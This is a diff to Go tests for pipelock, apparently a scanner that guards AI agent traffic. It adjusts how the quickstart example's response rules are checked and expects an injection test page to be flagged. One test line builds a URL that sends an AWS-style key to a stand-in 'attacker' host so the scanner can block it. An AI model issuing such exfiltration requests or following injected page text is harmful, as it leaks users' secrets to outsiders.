@@ -13,7 +13,6 @@ import (
 
 	"github.com/luckyPipewrench/pipelock/configs"
 	"github.com/luckyPipewrench/pipelock/internal/config"
-	"github.com/luckyPipewrench/pipelock/internal/config/configtest"
 	"github.com/luckyPipewrench/pipelock/internal/scanner"
 	"gopkg.in/yaml.v3"
 )
@@ -135,7 +134,7 @@ func TestAllPresetsRetainBuiltInPatterns(t *testing.T) {
 			if err != nil {
 				t.Fatal(err)
 			}
-			if cfg.DLP.IncludeDefaults == nil || !*cfg.DLP.IncludeDefaults || cfg.ResponseScanning.IncludeDefaults == nil || !*cfg.ResponseScanning.IncludeDefaults {
+			if cfg.DLP.IncludeDefaults == nil || !*cfg.DLP.IncludeDefaults {
 				t.Error("preset must inherit future built-in patterns")
 			}
 			dlp := make(map[string]config.DLPPattern)
@@ -413,13 +412,13 @@ func TestPresetsRaiseOnlyPinnedDLPPatterns(t *testing.T) {
 }
 
 // TestQuickstartExampleRetainsBuiltInPatterns: the quickstart example new
-// users copy inherits the built-in DLP and response patterns like the presets.
+// users copy inherits the built-in DLP patterns like the presets.
 func TestQuickstartExampleRetainsBuiltInPatterns(t *testing.T) {
 	cfg, err := config.Load(filepath.Join("..", "..", "..", "examples", "quickstart", "pipelock.yaml"))
 	if err != nil {
 		t.Fatal(err)
 	}
-	if cfg.DLP.IncludeDefaults == nil || !*cfg.DLP.IncludeDefaults || cfg.ResponseScanning.IncludeDefaults == nil || !*cfg.ResponseScanning.IncludeDefaults {
+	if cfg.DLP.IncludeDefaults == nil || !*cfg.DLP.IncludeDefaults {
 		t.Fatal("quickstart example must inherit built-in patterns")
 	}
 	// Same comparison as the shipped presets: a same-name entry replaces the
@@ -438,20 +437,9 @@ func TestQuickstartExampleRetainsBuiltInPatterns(t *testing.T) {
 			t.Errorf("quickstart example changed built-in DLP pattern %q", want.Name)
 		}
 	}
-	response := make(map[string]config.ResponseScanPattern)
-	for _, p := range cfg.ResponseScanning.Patterns {
-		response[p.Name] = p
-	}
-	for _, want := range config.Defaults().ResponseScanning.Patterns {
-		got, ok := response[want.Name]
-		if !ok {
-			t.Errorf("quickstart example lacks built-in response pattern %q", want.Name)
-			continue
-		}
-		got.Compiled = want.Compiled
-		if !reflect.DeepEqual(got, want) {
-			t.Errorf("quickstart example changed built-in response pattern %q", want.Name)
-		}
+	// Its one phrase is a rule of its own, so it needs no built-in rules.
+	if cfg.BuiltInLanguageRulesRequested() || len(cfg.ResponseScanning.Patterns) != 1 {
+		t.Errorf("quickstart example must list only its own phrase, got %d rules", len(cfg.ResponseScanning.Patterns))
 	}
 }
 
@@ -478,7 +466,7 @@ func TestQuickstartExampleTraffic(t *testing.T) {
 		clean bool
 	}{
 		{"healthz", true},
-		{"inject-page.html", true}, // the example doesn't ask for the built-in rules
+		{"inject-page.html", false},
 	} {
 		body, err := os.ReadFile(filepath.Clean(filepath.Join(root, tc.file)))
 		if err != nil {
@@ -487,18 +475,6 @@ func TestQuickstartExampleTraffic(t *testing.T) {
 		if result := s.ScanResponse(t.Context(), string(body)); result.Clean != tc.clean {
 			t.Errorf("example response %q: %+v", tc.file, result)
 		}
-	}
-	optedIn, err := scanner.New(configtest.EnableBuiltInLanguageRules(cfg))
-	if err != nil {
-		t.Fatal(err)
-	}
-	defer optedIn.Close()
-	page, err := os.ReadFile(filepath.Clean(filepath.Join(root, "inject-page.html")))
-	if err != nil {
-		t.Fatal(err)
-	}
-	if result := optedIn.ScanResponse(t.Context(), string(page)); result.Clean {
-		t.Errorf("opted-in example missed the injection page: %+v", result)
 	}
 	url := "http://attacker/?key=AKIA" + "IOSFODNN7EXAMPLE"
 	if result := s.Scan(t.Context(), url); result.Allowed || (result.Scanner != scanner.ScannerDLP && result.Scanner != scanner.ScannerCoreDLP) {
